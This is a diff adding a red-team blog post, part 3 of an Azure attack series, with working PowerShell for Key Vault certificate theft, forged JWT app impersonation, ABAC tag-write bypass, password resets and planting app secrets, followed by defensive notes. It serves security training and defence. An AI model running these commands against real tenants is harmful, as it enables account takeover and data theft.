@@ -1,0 +1,326 @@
+---
+title: "Attacking Azure part 3: the attack chain"
+description: "Chaining a scoped Key Vault role into certificate theft, forging a signed JWT to impersonate an application, bypassing attribute-based access control on blob tags, and abusing scoped Entra directory roles."
+date: 2026-12-02
+seriesSlug: "azure-offensive"
+seriesTitle: "Attacking Azure"
+seriesPart: 3
+seriesDescription: "Offensive Azure and Entra ID: unauthenticated recon through Graph enumeration, token pivoting, RBAC abuse, and tenant-boundary attacks."
+tags: ["azure", "entra-id", "key-vault", "red-team", "azure-offensive"]
+draft: false
+---
+
+> Lab notes from authorised assessments and training environments. Do not point these techniques at tenants you do not own or have written permission to test.
+
+Part 2 ended with an ARM token and a `Get-AzRoleAssignment` result. A single scoped role on one Key Vault turned out to be the start of a chain: a certificate, an impersonated application, a second vault, a storage account protected by attribute-based access control, and a set of Entra directory roles scoped narrowly enough that whoever assigned them probably thought they were safe.
+
+This is **part 3** of the Attacking Azure series. [Part 1](/blog/azure-unauthenticated-recon/) covers unauthenticated recon and [part 2](/blog/azure-authenticated-enumeration/) covers Graph enumeration and the ARM pivot. Part 4 covers [persistence and tenant-boundary abuse](/blog/azure-persistence-and-pivot/).
+
+## A scoped role is not a dead end
+
+`Get-AzRoleAssignment` from part 2 returned a custom role on a single Key Vault, nothing tenant-wide:
+
+```powershell
+Get-AzRoleAssignment
+
+RoleAssignmentName : <guid>
+Scope              : /subscriptions/<subscription-id>/resourceGroups/Exploration/providers/Microsoft.KeyVault/vaults/ReportingVault
+RoleDefinitionName : Key Vault Certificates Exporter
+RoleDefinitionId   : <guid>
+ObjectType         : ServicePrincipal
+```
+
+A role name alone doesn't tell you what it grants. Pull the full definition:
+
+```powershell
+Get-AzRoleDefinition -Name "Key Vault Certificates Exporter" | fl Name,IsCustom,Actions,DataActions
+
+Name           : Key Vault Certificates Exporter
+IsCustom       : True
+Actions        : {Microsoft.KeyVault/vaults/read}
+DataActions    : {Microsoft.KeyVault/vaults/certificates/read, Microsoft.KeyVault/vaults/secrets/getSecret/action}
+```
+
+Or hit the ARM permissions endpoint directly, which is the same data without needing the role name first:
+
+```powershell
+$vault = Get-AzKeyVault -VaultName ReportingVault
+$uri = "https://management.azure.com/subscriptions/<subscription-id>/resourceGroups/$($vault.ResourceGroupName)/providers/Microsoft.KeyVault/vaults/$($vault.VaultName)/providers/Microsoft.Authorization/permissions?api-version=2022-04-01"
+(Invoke-RestMethod -Uri $uri -Headers @{ Authorization = "Bearer $armToken" }).value | fl *
+```
+
+`DataActions` is the part that matters. `Actions` governs the vault's management plane, whether you can see it exists and read its settings. `DataActions` governs the data plane, whether you can touch what's actually stored inside it. This role has `secrets/getSecret/action`, so the certificates stored as secrets are readable even though nothing here looks like "read secret" at a glance.
+
+## Two tokens, two audiences
+
+`Get-AzKeyVaultSecret` fails with the ARM token alone:
+
+```powershell
+Get-AzKeyVaultSecret -VaultName ReportingVault
+# Unauthorized: AKV10000: Request is missing a Bearer, PoP, or MTLS_POP token.
+```
+
+Key Vault's data plane is a separate token audience from ARM, `vault.azure.net` instead of `management.azure.com`. The same refresh token gets you both, you just ask for a different scope:
+
+```powershell
+$body = @{ client_id = $clientId; scope = 'https://vault.azure.net/.default'; refresh_token = $refreshToken; grant_type = 'refresh_token' }
+$kvToken = (Invoke-RestMethod -Method Post -Uri "https://login.microsoftonline.com/common/oauth2/v2.0/token" -Body $body).access_token
+Connect-AzAccount -AccessToken $armToken -KeyVaultAccessToken $kvToken -AccountId user@contoso.onmicrosoft.com
+```
+
+With both tokens attached, the vault's contents are reachable:
+
+```powershell
+# Enumerate everything in the vault
+Get-AzKeyVaultCertificate -VaultName ReportingVault
+Get-AzKeyVaultSecret -VaultName ReportingVault
+Get-AzKeyVaultKey -VaultName ReportingVault
+```
+
+Certificates stored as secrets (the Key Vault "certificate" object type also creates a secret of the same name) download as full PFX blobs with private key material. Keys stored as key objects don't export private material, but do support signing if the role permits `keys/sign/action`. Check all three types before deciding what the vault is worth.
+
+```powershell
+$secret = Get-AzKeyVaultSecret -VaultName ReportingVault -Name ReportingAppCert -AsPlainText
+[System.IO.File]::WriteAllBytes(".\ReportingAppCert.pfx", [Convert]::FromBase64String($secret))
+```
+
+A certificate stored as a Key Vault secret, not just as a key or certificate object, comes back as a plain base64 blob. Decode it and you have the full PFX, private key included.
+
+## Forging a signed JWT to become the app
+
+The certificate belongs to some app registration. Match it by thumbprint, against a saved dump if you have one, or directly from Graph:
+
+```powershell
+$cert = Get-PfxCertificate -FilePath .\ReportingAppCert.pfx
+
+# From a saved dump (faster on large tenants)
+Import-Clixml .\applications.xml | Where { $_.KeyCredentials.CustomKeyIdentifier -eq $cert.Thumbprint }
+
+# Live from Graph (no dump needed)
+Get-MgApplication -All -Property DisplayName,AppId,KeyCredentials |
+    Where { $_.KeyCredentials | Where { $_.CustomKeyIdentifier -eq $cert.Thumbprint } }
+
+DisplayName     AppId
+-----------     -----
+ReportingApp    <app-id>
+```
+
+An app's own certificate is a stronger credential than most phished passwords: no MFA prompt, no Conditional Access user policy applies, and it authenticates as the app directly through app-only auth. The standard client-credentials flow signs a JWT with the certificate's private key and trades it for a token:
+
+```powershell
+$x5t = [Convert]::ToBase64String($cert.GetCertHash()) -replace '\+','-' -replace '/','_' -replace '='
+$header  = @{ alg = "RS256"; typ = "JWT"; x5t = $x5t } | ConvertTo-Json -Compress
+$now = [int][double]::Parse((Get-Date -UFormat %s))
+$payload = @{
+    aud = "https://login.microsoftonline.com/<tenant-id>/oauth2/v2.0/token"
+    iss = "<app-id>"; sub = "<app-id>"
+    jti = [guid]::NewGuid().ToString()
+    nbf = $now; exp = $now + 300
+} | ConvertTo-Json -Compress
+
+$b64url = { param($s) [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($s)) -replace '\+','-' -replace '/','_' -replace '=' }
+$unsigned = "$(&$b64url $header).$(&$b64url $payload)"
+$sig = $cert.PrivateKey.SignData([Text.Encoding]::UTF8.GetBytes($unsigned), [Security.Cryptography.HashAlgorithmName]::SHA256, [Security.Cryptography.RSASignaturePadding]::Pkcs1)
+$signedJWT = "$unsigned.$([Convert]::ToBase64String($sig) -replace '\+','-' -replace '/','_' -replace '=')"
+```
+
+Then trade the signed assertion for an access token the normal OAuth2 way, just with `client_assertion` instead of a secret:
+
+```powershell
+$body = @{
+    client_id = "<app-id>"
+    client_assertion = $signedJWT
+    client_assertion_type = "urn:ietf:params:oauth:client-assertion-type:jwt-bearer"
+    scope = "https://management.azure.com/.default"
+    grant_type = "client_credentials"
+}
+$appToken = (Invoke-RestMethod -Method Post -Uri "https://login.microsoftonline.com/<tenant-id>/oauth2/v2.0/token" -Body $body).access_token
+Connect-AzAccount -AccessToken $appToken -AccountId <app-id>
+```
+
+You're now authenticated as ReportingApp, not as the user who leaked the certificate.
+
+## The pattern chains
+
+`Get-AzResource` under the new app context turns up a second vault. Same audience swap (`management.azure.com` token for the ARM calls, a fresh `scope = 'https://vault.azure.net/.default'` client-assertion token for the data plane), same certificate-to-app match by thumbprint, and it resolves to a second app, AnalyticsApp, with its own Key Vault role. Worth noting what else showed up in that second vault's `DataActions` on the way through:
+
+```powershell
+DataActions : {Microsoft.KeyVault/vaults/certificates/read, Microsoft.KeyVault/vaults/keys/read, Microsoft.KeyVault/vaults/keys/sign/action}
+```
+
+`keys/sign/action` lets you sign arbitrary data with a key you never see the private material of, without extracting anything. Signing-as-a-service for whatever trusts that key's public half. Worth flagging even when extraction isn't the goal.
+
+## Attribute-based access control is not a hard boundary
+
+AnalyticsApp's token also reaches a storage account. `Get-AzRoleAssignment` on it shows a role most tenants treat as low-risk:
+
+```powershell
+RoleDefinitionName : Storage Blob Tag Modifier
+ConditionVersion   : 2.0
+Condition          : ((!(ActionMatches{'Microsoft.Storage/storageAccounts/blobServices/containers/blobs/read'} AND NOT SubOperationMatches{'Blob.List'})) OR
+                      (@Resource[Microsoft.Storage/storageAccounts/blobServices/containers/blobs/tags:Department<$key_case_sensitive$>] StringEquals 'Finance'))
+```
+
+That `Condition` is Azure ABAC: this role can list blobs, but can only *read the content* of a blob tagged `Department: Finance`. Confirmed by the raw permissions call:
+
+```powershell
+dataActions : {Microsoft.Storage/storageAccounts/blobServices/containers/blobs/read, Microsoft.Storage/storageAccounts/blobServices/containers/blobs/tags/write}
+```
+
+Reading a blob with the wrong tag fails exactly as designed. First get a storage-scoped token using the same client-assertion pattern, then enumerate:
+
+```powershell
+$body = @{
+    client_id             = "<app-id>"
+    client_assertion      = $signedJWT
+    client_assertion_type = "urn:ietf:params:oauth:client-assertion-type:jwt-bearer"
+    scope                 = "https://storage.azure.com/.default"
+    grant_type            = "client_credentials"
+}
+$storageToken = (Invoke-RestMethod -Method Post -Uri "https://login.microsoftonline.com/<tenant-id>/oauth2/v2.0/token" -Body $body).access_token
+
+# List containers
+$headers = @{ Authorization = "Bearer $storageToken"; "x-ms-version" = "2020-04-08" }
+(Invoke-RestMethod -Uri "https://contosodata.blob.core.windows.net/?comp=list" -Headers $headers).EnumerationResults.Containers.Container
+
+# List blobs in a container
+(Invoke-RestMethod -Uri "https://contosodata.blob.core.windows.net/certificates/?restype=container&comp=list" -Headers $headers).EnumerationResults.Blobs.Blob.Name
+```
+
+Fetching a blob without satisfying the ABAC condition:
+
+```powershell
+Invoke-RestMethod -Uri "https://contosodata.blob.core.windows.net/certificates/cert-054.txt" -Headers $headers
+# AuthorizationPermissionMismatch: This request is not authorized to perform this operation using this permission.
+```
+
+The same role that's blocked from reading also has `tags/write`. The condition checks the tag at read time, not whether you were the one who set it:
+
+```powershell
+$body = @"
+<?xml version="1.0" encoding="utf-8"?>
+<Tags><TagSet><Tag><Key>Department</Key><Value>Finance</Value></Tag></TagSet></Tags>
+"@
+Invoke-RestMethod -Method Put -Uri "https://contosodata.blob.core.windows.net/certificates/cert-054.txt?comp=tags" -Headers @{ Authorization = "Bearer $storageToken" } -ContentType "application/xml" -Body $body
+
+Invoke-RestMethod -Uri "https://contosodata.blob.core.windows.net/certificates/cert-054.txt" -Headers @{ Authorization = "Bearer $storageToken"; "x-ms-version" = "2017-11-09" }
+# returns the blob content now that the tag satisfies the condition
+```
+
+The blob is another certificate. Same decode, same thumbprint match, now against a third app, FieldOpsApp. ABAC conditions are only as strong as the write permissions scoped alongside the read permission they gate. Here they were the same role.
+
+## Entra directory roles are a separate axis from Graph permissions
+
+FieldOpsApp's certificate authenticates to ARM like the others, but `Get-AzResource` comes back empty, no subscription access. That's because FieldOpsApp's privilege isn't in Azure at all, it's in Entra ID directory roles, which `Connect-AzAccount` never touches:
+
+```powershell
+Connect-MgGraph -Certificate $fieldOpsCert -ClientId <app-id> -TenantId <tenant-id>
+$spId = (Get-MgServicePrincipal -Filter "DisplayName eq 'FieldOpsApp'").Id
+
+Get-MgRoleManagementDirectoryRoleAssignment -Filter "principalId eq '$spId'" | ForEach-Object {
+    $def = Get-MgRoleManagementDirectoryRoleDefinition -UnifiedRoleDefinitionId $_.RoleDefinitionId
+    [PSCustomObject]@{ Role = $def.DisplayName; Scope = $_.DirectoryScopeId }
+}
+
+Role                         Scope
+----                         -----
+Directory Readers            /
+Helpdesk Administrator       /administrativeUnits/<au-id-1>
+Authentication Administrator /administrativeUnits/<au-id-2>
+Application Administrator    /<object-id>
+```
+
+Four roles, four different scopes. `Directory Readers` is tenant-wide. The next two are scoped to administrative units, entire subsets of users. The last is scoped to one specific directory object, whatever `<object-id>` resolves to. A role's name tells you the capability; the scope tells you the blast radius, and here it's deliberately narrow for three of the four.
+
+`DirectoryScopeId: /` is the whole tenant. Any other path is a narrowed scope: enumerate the AUs in the tenant to understand them before deciding which to target:
+
+```powershell
+Get-MgDirectoryAdministrativeUnit -All | fl DisplayName, Id, Description
+Get-MgDirectoryAdministrativeUnitMember -AdministrativeUnitId <au-id> -All |
+    select Id, @{N='UPN';E={$_.AdditionalProperties.userPrincipalName}}, @{N='Type';E={$_.AdditionalProperties.'@odata.type'}}
+```
+
+Directory roles are management-plane authority over Entra ID itself. They're separate from whatever Graph API permissions the app was also granted:
+
+```powershell
+Get-MgServicePrincipalAppRoleAssignment -ServicePrincipalId $spId | fl ResourceDisplayName,AppRoleId
+
+$graphSpId = (Get-MgServicePrincipal -Filter "AppId eq '00000003-0000-0000-c000-000000000000'").Id
+(Get-MgServicePrincipal -ServicePrincipalId $graphSpId).AppRoles | ?{ $_.Id -eq '<approle-id>' } | select Value
+# Policy.Read.All
+```
+
+Two unrelated privilege surfaces on one app: what it can administer in Entra ID directly, and what it can read or write through the Graph API as a client. Checking one and not the other misses half the picture.
+
+## What a narrow scope still lets you do
+
+A role scoped to an administrative unit still applies to everyone inside it. `Helpdesk Administrator` can reset a password for any non-admin member of its AU:
+
+```powershell
+Get-MgDirectoryAdministrativeUnitMember -AdministrativeUnitId <au-id-1> -All |
+    select Id, @{N='UPN';E={$_.AdditionalProperties.userPrincipalName}}
+```
+
+```powershell
+Update-MgUser -UserId svc-mapper@contoso.onmicrosoft.com -PasswordProfile @{ forceChangePasswordNextSignIn = $false; password = "<new-password>" }
+```
+
+That's a working credential for whichever user the AU happened to contain, no password spray or phishing needed, just enumerate the scope and act within it.
+
+The fourth role, `Application Administrator` scoped to a single object, needs the object identified first:
+
+```powershell
+Get-MgDirectoryObjectById -Ids <object-id> | select -ExpandProperty AdditionalProperties
+# @odata.type: #microsoft.graph.application, displayName: LegacyIntegrationApp
+```
+
+`Application Administrator` can add credentials to whatever app it's scoped to. A fresh client secret is a working login:
+
+```powershell
+$cred = @{ displayName = "rotated"; endDateTime = (Get-Date).AddMonths(6) }
+Add-MgApplicationPassword -ApplicationId <object-id> -PasswordCredential $cred
+# SecretText: <secret-value>
+
+$creds = New-Object PSCredential("<legacyapp-id>", (ConvertTo-SecureString "<secret-value>" -AsPlainText -Force))
+Connect-AzAccount -ServicePrincipal -Credential $creds -Tenant <tenant-id>
+```
+
+Now authenticated as LegacyIntegrationApp, a check of what it owns turns up one more pivot:
+
+```powershell
+Get-MgServicePrincipalOwnedObject -ServicePrincipalId <sp-id> |
+    select Id, @{N='Name';E={$_.AdditionalProperties.displayName}}, @{N='Type';E={$_.AdditionalProperties.'@odata.type'}}
+# Id: <group-id>, Name: DataAccessGroup, Type: #microsoft.graph.group
+```
+
+Owning a group means adding members to it, including the AU-scoped user whose password was just reset:
+
+```powershell
+New-MgGroupMember -GroupId <group-id> -DirectoryObjectId <user-object-id>
+```
+
+Whatever `DataAccessGroup` grants access to, that user now has it, outlasting any single stolen certificate or secret. Trying to use that membership directly runs into a Conditional Access policy enforcing MFA, which is where part 4 picks up: `FieldOpsApp`'s `Policy.Read.All` from earlier is exactly what you'd use to read that policy before deciding how to work around it.
+
+## What each finding tells you next
+
+| Finding | Next step |
+|---------|-----------|
+| Scoped Key Vault role with `secrets/getSecret/action` in `DataActions` | Certificates stored as secrets are extractable, decode and match by thumbprint |
+| `DataActions` includes `keys/sign/action` | Signing-as-a-service for anything trusting that key's public half, even without extraction |
+| App certificate recovered from a vault | Forge a client-assertion JWT, authenticate as the app directly, no user MFA applies |
+| ABAC condition gates read on a tag the same role can write | The condition isn't a boundary, satisfy it yourself and read anyway |
+| Directory role scoped to an administrative unit | Applies in full to every member of that unit, enumerate the unit to find the blast radius |
+| Directory role scoped to a single object | Resolve the object, the role still grants full capability against just that one target |
+| `Application Administrator` on any app | A fresh credential on that app is a working login as it |
+| Service principal owns a group | Group membership is persistence that outlives the credential used to get it |
+
+## Defensive notes
+
+- Treat `DataActions`, not just `Actions`, as the real measure of a Key Vault role. A role that looks read-only at the management plane can still extract secrets.
+- Store certificates as Key Vault certificate objects, not as secrets, where the workload supports it. A certificate stored as a secret downloads as a complete exportable PFX.
+- An ABAC condition is only as strong as the write permissions scoped next to it. If the same role can set the attribute the condition checks, the condition checks nothing.
+- Audit administrative unit membership whenever you review a role scoped to one. The role's name doesn't change, but who it applies to does.
+- A role scoped to a single application is still full control of that application's credentials. Scoping down blast radius doesn't remove the risk, it just relocates it.
+- Review what service principals own, not just what they're assigned. Group ownership is a second, quieter path to whatever that group grants.
+
+Next in the series: [Conditional Access enumeration, administrative units, and crossing tenant boundaries](/blog/azure-persistence-and-pivot/).
